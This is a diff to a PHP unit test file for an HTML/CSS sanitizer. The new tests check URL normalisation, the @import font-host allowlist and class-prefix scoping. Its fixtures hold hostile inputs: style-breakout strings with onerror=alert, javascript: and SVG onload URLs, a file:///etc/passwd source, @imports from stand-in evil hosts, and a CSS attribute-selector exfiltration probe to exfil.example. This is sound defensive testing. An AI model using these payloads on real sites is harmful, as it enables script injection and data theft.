@@ -166,7 +166,7 @@ final class DialectSanitizerTest extends TestCase
         $this->assertStringContainsString('href="http://example.com/p"', $result->html);
         $this->assertStringContainsString('href="https://example.com/p"', $result->html);
         $this->assertStringContainsString('href="/docs/intro"', $result->html);
-        $this->assertStringContainsString('href="//cdn.example.com/p"', $result->html);
+        $this->assertStringContainsString('href="https://cdn.example.com/p"', $result->html);
         $this->assertStringContainsString('href="#section-1"', $result->html);
         $this->assertStringContainsString('href="mailto:hi@example.com"', $result->html);
         $this->assertStringContainsString('href="tel:+123456789"', $result->html);
@@ -179,7 +179,8 @@ final class DialectSanitizerTest extends TestCase
         $this->assertStringNotContainsString('data:image/svg+xml', $result->html);
 
         $this->assertStringContainsString('https://fonts.googleapis.com/css2?family=Inter', $result->leftoverCss);
-        $this->assertStringContainsString('//fonts.bunny.net/css?family=inter:400', $result->leftoverCss);
+        $this->assertStringContainsString('https://fonts.bunny.net/css?family=inter:400', $result->leftoverCss);
+        $this->assertStringNotContainsString('//fonts.bunny.net', str_replace('https://fonts.bunny.net', '', $result->leftoverCss));
         $this->assertStringNotContainsString('http://insecure.example', $result->leftoverCss);
         $this->assertStringNotContainsString('http://insecure.example', $result->css);
         $this->assertStringContainsString('url(https://cdn.example.com/bg.webp)', $result->css);
@@ -234,7 +235,7 @@ final class DialectSanitizerTest extends TestCase
     public function testCssNeutralizesStyleClosersPreservesPropertySyntaxAndRejectsCdataMarkers(): void
     {
         $nestedBreakout = '.ohc-a { content: "</sty</sty</style>le>le><img src=x onerror=alert(31)>"; --x: </style><img src=x onerror=alert(34)>; }';
-        $leftoverRange = "@property --gradient-angle { syntax: \"<angle>\"; initial-value: 0deg; inherits: false; }\n"
+        $leftoverRange = "@property --ohc-gradient-angle { syntax: \"<angle>\"; initial-value: 0deg; inherits: false; }\n"
             . '@media (width < 768px) { .ohc-a { content: "</sty</sty</style>le>le>"; } }';
 
         $result = $this->sanitizer->sanitize(new DialectPayload('<div class="ohc-a">ok</div>', $nestedBreakout, $leftoverRange));
@@ -247,16 +248,16 @@ final class DialectSanitizerTest extends TestCase
         $this->assertStringContainsString('\\3c /', $result->leftoverCss);
 
         // RC-7: @property syntax "<angle>" and media range "<" survive byte-exact.
-        $this->assertStringContainsString('@property --gradient-angle { syntax: "<angle>"; initial-value: 0deg; inherits: false; }', $result->leftoverCss);
+        $this->assertStringContainsString('@property --ohc-gradient-angle { syntax: "<angle>"; initial-value: 0deg; inherits: false; }', $result->leftoverCss);
         $this->assertStringContainsString('@media (width < 768px)', $result->leftoverCss);
 
-        // Clean @property alone emits zero findings.
+        // Clean prefixed @property alone emits zero findings.
         $propOnly = $this->sanitizer->sanitize(new DialectPayload(
             '<div class="ohc-a">ok</div>',
             '',
-            '@property --gradient-angle { syntax: "<angle>"; initial-value: 0deg; inherits: false; }'
+            '@property --ohc-gradient-angle { syntax: "<angle>"; initial-value: 0deg; inherits: false; }'
         ));
-        $this->assertSame('@property --gradient-angle { syntax: "<angle>"; initial-value: 0deg; inherits: false; }', $propOnly->leftoverCss);
+        $this->assertSame('@property --ohc-gradient-angle { syntax: "<angle>"; initial-value: 0deg; inherits: false; }', $propOnly->leftoverCss);
         $this->assertSame([], $propOnly->findings);
 
         // Closing </div> inside <style> must also be neutralized so libxml2 cannot break out.
@@ -395,7 +396,7 @@ final class DialectSanitizerTest extends TestCase
             ".ohc-page-abc { display: block; }\n.ohc-title-1 { animation: ohc-kf-fade 1s; }\n@keyframes ohc-kf-fade { from { opacity: 0; } to { opacity: 1; } }",
             "@import url('https://fonts.googleapis.com/css2?family=Inter');\n"
             . "@font-face { font-family: 'Inter'; src: url('https://cdn.example.com/i.woff2'); }\n"
-            . "@property --angle { syntax: \"<angle>\"; initial-value: 0deg; inherits: false; }\n"
+            . "@property --ohc-angle { syntax: \"<angle>\"; initial-value: 0deg; inherits: false; }\n"
             . "@media (min-width: 768px) { .ohc-page-abc h1 { font-size: 40px; } }"
         ));
         $this->assertStringContainsString('ohc-title-1', $valid->html);
@@ -779,6 +780,168 @@ CSS;
             '78 img src file scheme' => ['<img src="file:///etc/passwd" alt="x">'],
             '79 a href blob scheme' => ['<a href="blob:https://evil.example/1234">x</a>'],
         ];
+    }
+
+    /**
+     * Regression for C6 H1:
+     * Protocol-relative //host URLs normalize to https://, image-set() / -webkit-image-set() / src()
+     * are validated like url(), and @import is restricted to the filterable web-font host allowlist.
+     */
+    public function testH1NormalizesProtocolRelativeValidatesImageSetAndAllowlistsImports(): void
+    {
+        $html = '<div class="ohc-root">'
+            . '<a href="//evil.example/a">link</a>'
+            . '<img src="//cdn.example/img.png" srcset="//s1.example/a.png 1x, //s2.example/b.png 2x">'
+            . '<video poster="//vid.example/p.jpg"></video>'
+            . '<form action="//form.example/submit"><button formaction="//btn.example/go">Go</button></form>'
+            . '<svg><a href="//svg.example/link"><text>t</text></a></svg>'
+            . '</div>';
+
+        $css = '.ohc-root{'
+            . 'background-image:url("//bg.example/1.png");'
+            . 'mask-image:image-set("//im1.example/a.png" 1x, url("//im2.example/b.png") 2x);'
+            . 'cursor:-webkit-image-set("//cur.example/c.png" 1x),auto;'
+            . 'content:src("//src.example/d.png");'
+            . '}'
+            . '.ohc-bad{'
+            . 'background-image:image-set("javascript:alert(1)" 1x);'
+            . 'mask-image:-webkit-image-set("data:image/svg+xml,<svg onload=alert(1)></svg>" 1x);'
+            . 'content:src("javascript:alert(2)");'
+            . '}';
+
+        $leftover = '@import url("https://fonts.googleapis.com/css2?family=Inter&display=swap");' . "\n"
+            . '@import url("//fonts.bunny.net/css?family=inter:400");' . "\n"
+            . '@import url("https://evil.example/theme.css");' . "\n"
+            . '@import "//evil2.example/steal.css";' . "\n"
+            . '@import url("http://fonts.googleapis.com/css?family=Insecure");' . "\n"
+            . '@font-face{font-family:Demo;src:url("//font.example/f.woff2") format("woff2");}';
+
+        $res = $this->sanitizer->sanitize(new DialectPayload($html, $css, $leftover), ['requiredPrefix' => 'ohc-']);
+
+        // Protocol-relative URLs normalized to explicit https:// in HTML and CSS
+        $this->assertStringContainsString('href="https://evil.example/a"', $res->html);
+        $this->assertStringContainsString('src="https://cdn.example/img.png"', $res->html);
+        $this->assertStringContainsString('https://s1.example/a.png 1x', $res->html);
+        $this->assertStringContainsString('https://s2.example/b.png 2x', $res->html);
+        $this->assertStringContainsString('poster="https://vid.example/p.jpg"', $res->html);
+        $this->assertStringContainsString('action="https://form.example/submit"', $res->html);
+        $this->assertStringContainsString('formaction="https://btn.example/go"', $res->html);
+        $this->assertStringContainsString('https://bg.example/1.png', $res->css);
+        $this->assertStringContainsString('https://im1.example/a.png', $res->css);
+        $this->assertStringContainsString('https://im2.example/b.png', $res->css);
+        $this->assertStringContainsString('https://cur.example/c.png', $res->css);
+        $this->assertStringContainsString('https://src.example/d.png', $res->css);
+        $this->assertStringNotContainsString('"//', $res->css);
+        $this->assertStringNotContainsString('"//', $res->leftoverCss);
+
+        // Unsafe image-set() / -webkit-image-set() / src() neutralized
+        $this->assertStringNotContainsString('javascript:', strtolower($res->css));
+        $this->assertStringNotContainsString('onload', strtolower($res->css));
+
+        // @import allowlist: fonts.googleapis.com (https) and //fonts.bunny.net (-> https) kept;
+        // evil.example, //evil2.example, and insecure http://fonts.googleapis.com stripped!
+        $this->assertStringContainsString('https://fonts.googleapis.com/css2?family=Inter', $res->leftoverCss);
+        $this->assertStringContainsString('https://fonts.bunny.net/css?family=inter:400', $res->leftoverCss);
+        $this->assertStringNotContainsString('evil.example', $res->leftoverCss);
+        $this->assertStringNotContainsString('evil2.example', $res->leftoverCss);
+        $this->assertStringNotContainsString('http://fonts.googleapis.com', $res->leftoverCss);
+        $this->assertStringContainsString('https://font.example/f.woff2', $res->leftoverCss);
+
+        $disallowedImport = $this->findByType($res->findings, 'stripped_disallowed_import');
+        $this->assertNotNull($disallowedImport);
+        $this->assertSame(2, $disallowedImport->count);
+        $this->assertNotNull($this->findByType($res->findings, 'stripped_unsafe_css'));
+
+        // Filter oxy_html_converter_allowed_import_hosts can extend the allowlist
+        add_filter(
+            'oxy_html_converter_allowed_import_hosts',
+            static fn (array $hosts): array => array_merge($hosts, ['fonts.custom.example'])
+        );
+        $filtered = $this->sanitizer->sanitize(
+            new DialectPayload('<div class="ohc-a">x</div>', '', '@import url("https://fonts.custom.example/f.css");'),
+            ['requiredPrefix' => 'ohc-']
+        );
+        $this->assertStringContainsString('https://fonts.custom.example/f.css', $filtered->leftoverCss);
+        $this->assertNull($this->findByType($filtered->findings, 'stripped_disallowed_import'));
+        remove_all_filters();
+
+        // Attribute-selector exfiltration via image-set() with //host is normalized and flagged
+        $exfil = $this->sanitizer->sanitize(
+            new DialectPayload('<div class="ohc-a">x</div>', '', '.ohc-a[data-tok^="a"]{background-image:image-set("//exfil.example/a" 1x);}'),
+            ['requiredPrefix' => 'ohc-']
+        );
+        $this->assertStringContainsString('https://exfil.example/a', $exfil->leftoverCss);
+        $this->assertNotNull($this->findByType($exfil->findings, 'css_attr_selector_external_url'));
+    }
+
+    /**
+     * Regression for C6 M4 & L6 (all prefix-poc.php vectors):
+     * Complex selector subject scoping, sibling combinators, :is/:where/:not/:has,
+     * nesting &, @scope/@layer/media root subjects, unbalanced parens/brackets,
+     * and @property/@counter-style prefixing.
+     */
+    #[DataProvider('c6PrefixBypassProvider')]
+    public function testM4AndL6RejectUnscopedSelectorsAndUnprefixedGlobalAtRules(string $css, string $leftoverCss = ''): void
+    {
+        $this->expectException(InvalidArgumentException::class);
+        $this->sanitizer->sanitize(
+            new DialectPayload('<div class="ohc-a">x</div>', $css, $leftoverCss),
+            ['requiredPrefix' => 'ohc-']
+        );
+    }
+
+    /**
+     * @return array<string, array{0: string, 1?: string}>
+     */
+    public static function c6PrefixBypassProvider(): array
+    {
+        return [
+            'sibling universal (~ *)' => ['.ohc-a ~ * { color: red; }'],
+            'adjacent sibling type (+ p)' => ['.ohc-a + p { color: red; }'],
+            'unbalanced close paren' => ['.ohc-a), body { color: red; }'],
+            'unbalanced close bracket' => ['.ohc-a], body { color: red; }'],
+            'nested @scope body' => ['@scope (.ohc-a) { body { color: red; } }'],
+            'nested @layer body' => ['@layer base { body { color: red; } }'],
+            'nested @media html' => ['@media all { html { color: red; } }'],
+            ':is with unprefixed branch' => [':is(.ohc-a, body) { color: red; }'],
+            ':where(body:has(.ohc-a))' => [':where(body:has(.ohc-a)) { color: red; }'],
+            ':not(.ohc-a) unscoped' => ['p:not(.ohc-a) { color: red; }'],
+            'nested & ~ * escape' => ['.ohc-a { & ~ * { color: red; } }'],
+            'nested :not(&) escape' => ['.ohc-a { :not(&) { color: red; } }'],
+            'nested :has(&) escape' => ['.ohc-a { body:has(&) { color: red; } }'],
+            'leftover unprefixed body' => ['', 'body { background: #000; }'],
+            'leftover @layer body' => ['', '@layer x { body { background: #000; } }'],
+            'leftover @scope body' => ['', '@scope (.ohc-a) { body { background: #000; } }'],
+            'leftover nested & ~ *' => ['', '.ohc-a { & ~ * { display: none; } }'],
+            'unprefixed @keyframes' => ['@keyframes spin { from { opacity: 0; } to { opacity: 1; } }'],
+            'unprefixed @property' => ['', '@property --global-x { syntax: "<color>"; inherits: false; initial-value: red; }'],
+            'unprefixed @counter-style' => ['', '@counter-style custom-bullets { system: cyclic; symbols: "*"; }'],
+        ];
+    }
+
+    public function testM4AndL6AllowProperlyScopedSelectorsPrefixedAtRulesAndDiscloseFontFace(): void
+    {
+        $css = '.ohc-a > p { color: red; }'
+            . '.ohc-a .ohc-b { display: flex; }'
+            . '.ohc-a ~ .ohc-b { margin-top: 8px; }'
+            . ':is(.ohc-a, .ohc-b) > span { font-weight: 700; }'
+            . '.ohc-a:has(> .ohc-b) { outline: 2px solid green; }';
+
+        $leftover = '@property --ohc-accent { syntax: "<color>"; inherits: true; initial-value: #111; }'
+            . '@counter-style ohc-dots { system: cyclic; symbols: "•"; }'
+            . '@font-face { font-family: "DemoFont"; src: url("https://fonts.gstatic.com/s/demo.woff2") format("woff2"); }';
+
+        $res = $this->sanitizer->sanitize(
+            new DialectPayload('<div class="ohc-a"><p>ok</p></div>', $css, $leftover),
+            ['requiredPrefix' => 'ohc-']
+        );
+
+        $this->assertStringContainsString('.ohc-a > p', $res->css);
+        $this->assertStringContainsString('@property --ohc-accent', $res->leftoverCss);
+        $this->assertStringContainsString('@counter-style ohc-dots', $res->leftoverCss);
+        $fontFinding = $this->findByType($res->findings, 'declared_font_face');
+        $this->assertNotNull($fontFinding);
+        $this->assertSame(1, $fontFinding->count);
     }
 
     /**
